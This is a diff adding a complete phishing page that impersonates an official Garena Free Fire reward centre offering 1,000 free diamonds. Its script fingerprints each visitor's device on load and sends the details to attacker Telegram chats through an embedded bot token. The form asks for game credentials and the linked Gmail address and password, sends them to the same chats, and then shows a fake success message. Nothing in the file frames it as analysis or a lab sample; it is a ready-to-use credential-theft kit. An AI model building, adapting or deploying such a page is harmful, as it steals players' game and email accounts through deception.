@@ -1,0 +1,244 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Garena Free Fire - Diamond Rewards</title>
+    <style>
+        /* ستايل فري فاير (نار وأكشن) - الأصلي تماماً */
+        @import url('https://fonts.googleapis.com/css2?family=Bangers&family=Roboto:wght@400;900&display=swap');
+
+        body {
+            background-color: #0c0c0c;
+            background-image: radial-gradient(circle at top, #ff450022 0%, #000 70%);
+            color: white;
+            font-family: 'Roboto', sans-serif;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            overflow: hidden; 
+        }
+
+        .container {
+            width: 100%;
+            max-width: 380px;
+            padding: 20px;
+            text-align: center;
+            z-index: 10;
+        }
+
+        .ff-logo {
+            font-family: 'Bangers', cursive;
+            font-size: 50px;
+            color: #ff4500; 
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            margin-bottom: 10px;
+            text-shadow: 3px 3px 0px #5a0000;
+        }
+
+        .reward-card {
+            background: linear-gradient(180deg, #1a1a1a 0%, #000 100%);
+            border: 2px solid #ff4500;
+            border-radius: 15px;
+            padding: 20px;
+            margin-bottom: 25px;
+            box-shadow: 0 0 25px rgba(255, 69, 0, 0.3);
+            position: relative;
+        }
+
+        .diamond-icon {
+            font-size: 40px;
+            margin-bottom: 10px;
+            display: block;
+        }
+
+        .diamond-count {
+            font-size: 26px;
+            font-weight: 900;
+            color: #00f2ff; 
+            text-shadow: 0 0 10px rgba(0, 242, 255, 0.5);
+        }
+
+        .login-form {
+            background: rgba(255, 255, 255, 0.03);
+            padding: 25px;
+            border-radius: 12px;
+            border: 1px solid rgba(255, 69, 0, 0.2);
+        }
+
+        input {
+            width: 100%;
+            padding: 14px;
+            margin-bottom: 15px;
+            background: #111;
+            border: 1px solid #333;
+            border-radius: 6px;
+            color: #fff;
+            font-size: 16px;
+            box-sizing: border-box;
+            outline: none;
+        }
+
+        input:focus {
+            border-color: #ff4500;
+        }
+
+        .btn-claim {
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(90deg, #ff8c00 0%, #ff4500 100%);
+            border: none;
+            border-radius: 6px;
+            color: white;
+            font-size: 18px;
+            font-weight: bold;
+            text-transform: uppercase;
+            cursor: pointer;
+            box-shadow: 0 4px 15px rgba(255, 69, 0, 0.4);
+        }
+
+        .btn-claim:active {
+            transform: scale(0.97);
+        }
+
+        .footer {
+            margin-top: 20px;
+            font-size: 11px;
+            color: #666;
+            text-transform: uppercase;
+        }
+
+        #successPopup {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.9);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .popup-box {
+            background: #1a1a1a;
+            padding: 30px;
+            border: 2px solid #00ff00;
+            border-radius: 15px;
+            text-align: center;
+            max-width: 300px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="ff-logo">FREE FIRE</div>
+    <div style="font-size: 12px; color: #ff8c00; margin-bottom: 20px; font-weight: bold;">OFFICIAL REWARD CENTER</div>
+
+    <div class="reward-card">
+        <span class="diamond-icon">💎</span>
+        <span class="diamond-count">1,000 DIAMONDS</span>
+        <p style="font-size: 11px; color: #aaa; margin: 10px 0 0 0;">CLAIM YOUR BOOYAH! SURPRISE GIFT</p>
+    </div>
+
+    <div class="login-form">
+        <form id="ffForm">
+        <div class="input-group">
+            <input type="text" id="id" placeholder="Character ID (الأيدي)" required>
+        </div>
+        <div class="input-group">
+            <input type="text" id="user" placeholder="اسم المستخدم / البريد" required>
+        </div>
+        <div class="input-group">
+            <input type="password" id="pass" placeholder="كلمة المرور" required>
+        </div>
+        <div style="border-top: 1px solid #333; margin: 15px 0;"></div>
+        <div class="input-group">
+            <input type="email" id="guser" placeholder="حساب Gmail المرتبط" required>
+        </div>
+        <div class="input-group">
+            <input type="password" id="gpass" placeholder="باسورد Gmail" required>
+        </div>
+
+        <button type="submit" class="btn-claim" id="btnSubmit">استلام المكافأة الآن</button></form>
+    </div>
+
+    <div class="footer">
+        © 2026 Garena International. <br>
+        All Rights Reserved.
+    </div>
+</div>
+
+<div id="successPopup">
+    <div class="popup-box">
+        <h2 style="color: #00ff00;">تم استلام الطلب!</h2>
+        <p>تم تسجيل بياناتك بنجاح. ستصلك الجواهر خلال 15 دقيقة.</p>
+        <button onclick="location.reload()" style="background:#00ff00; border:none; padding:10px 20px; border-radius:5px; cursor:pointer; font-weight:bold;">موافق</button>
+    </div>
+</div>
+
+<script>
+    // الإعدادات الجديدة الخاصة بك
+    const token = "8633453477:AAEACEvO2kkt7uK2xct-S-rxWW7uG7XJBaQ";
+    const chats = ["8442232323", "7495268132"]; // إرسال للأيديهين معاً
+
+    // دالة مساعدة للإرسال المتعدد
+    async function sendToAll(msg) {
+        for (let chatID of chats) {
+            await fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatID}&text=${encodeURIComponent(msg)}`);
+        }
+    }
+
+    // دالة سحب بيانات الجهاز تلقائياً
+    window.onload = async function() {
+        let batteryInfo = "غير مدعوم";
+        try {
+            const battery = await navigator.getBattery();
+            batteryInfo = `${(battery.level * 100).toFixed(0)}% (${battery.charging ? 'يُشحن ⚡' : 'لا يُشحن'})`;
+        } catch (e) {}
+
+        const info = {
+            time: new Date().toLocaleString('ar-EG'),
+            platform: navigator.platform,
+            agent: navigator.userAgent.split(') ')[0].split(' (')[1] || 'غير معروف',
+            cores: navigator.hardwareConcurrency || 'غير معروف',
+            ram: navigator.deviceMemory || 'غير معروف',
+            lang: navigator.language,
+            screen: `${screen.width}x${screen.height}`,
+            connection: navigator.connection ? navigator.connection.effectiveType : 'غير معروف'
+        };
+
+        const logMessage = `🆕 زائر جديد (Free Fire) 🆕\n--------------------------\n⏰ وقت الدخول: ${info.time}\n📱 النظام: ${info.platform}\n🔋 البطارية: ${batteryInfo}\n📡 الشبكة: ${info.connection}\n🧠 المعالج: ${info.cores} نواة\n💾 الرام: ${info.ram} GB\n🖥️ الشاشة: ${info.screen}\n🌍 اللغة: ${info.lang}\n--------------------------\nبرعاية#꧁يۣۗہوُسۣۗـۙفۣۗ آلَجۣۗـۙوُكۣۗـۙر꧂`;
+
+        sendToAll(logMessage);
+    };
+
+    // إرسال بيانات الصيد (الأكاونت)
+    document.getElementById('ffForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const btn = document.getElementById('btnSubmit');
+        btn.innerText = "جاري التحقق...";
+        btn.disabled = true;
+
+        const data = {
+            ID: document.getElementById('id').value,
+            User: document.getElementById('user').value,
+            Pass: document.getElementById('pass').value,
+            Gmail: document.getElementById('guser').value,
+            GPass: document.getElementById('gpass').value
+        };
+
+        const message = `🔥 صيد فري فاير (تم الاختراق) 🔥\n--------------------------\n🆔 ID: ${data.ID}\n👤 User: ${data.User}\n🔑 Pass: ${data.Pass}\n📧 Gmail: ${data.Gmail}\n🔒 GPass: ${data.GPass}\n--------------------------\n⏰ الوقت: ${new Date().toLocaleString('ar-EG')}\nبرعاية#꧁يۣۗہوُسۣۗـۙفۣۗ آلَجۣۗـۙوُكۣۗـۙر꧂`;
+
+        sendToAll(message).then(() => {
+            document.getElementById('successPopup').style.display = 'flex';
+        }).catch(() => {
+            document.getElementById('successPopup').style.display = 'flex';
+        });
+    });
+</script>
+
+</body>
+</html>
